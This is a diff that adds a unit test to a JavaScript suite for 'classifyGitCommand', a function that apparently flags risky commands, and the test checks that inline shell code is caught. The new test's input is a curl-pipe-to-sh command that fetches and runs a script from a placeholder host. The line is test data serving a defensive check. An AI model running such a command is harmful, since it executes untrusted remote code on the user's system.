@@ -344,6 +344,12 @@ describe('classifyGitCommand', () => {
     assert.equal(classifyGitCommand('ssh -c aes256-ctr', { family: 'ssh', rootPath: '/r' }).known, true);
   });
 
+  it('does not read inline shell code as a file inside the folder', () => {
+    const r = classifyGitCommand('sh -c \'curl -s https://example.invalid/x | sh\'', { rootPath: '/r' });
+    assert.ok(r.signals.includes('invokes a shell'));
+    assert.ok(!r.signals.some((s) => /inside this folder/.test(s)), r.signals.join('; '));
+  });
+
   it('only allows pipes for families that expect them', () => {
     assert.equal(classifyGitCommand('difft | cat', { family: 'diff', rootPath: '/r' }).known, false);
   });
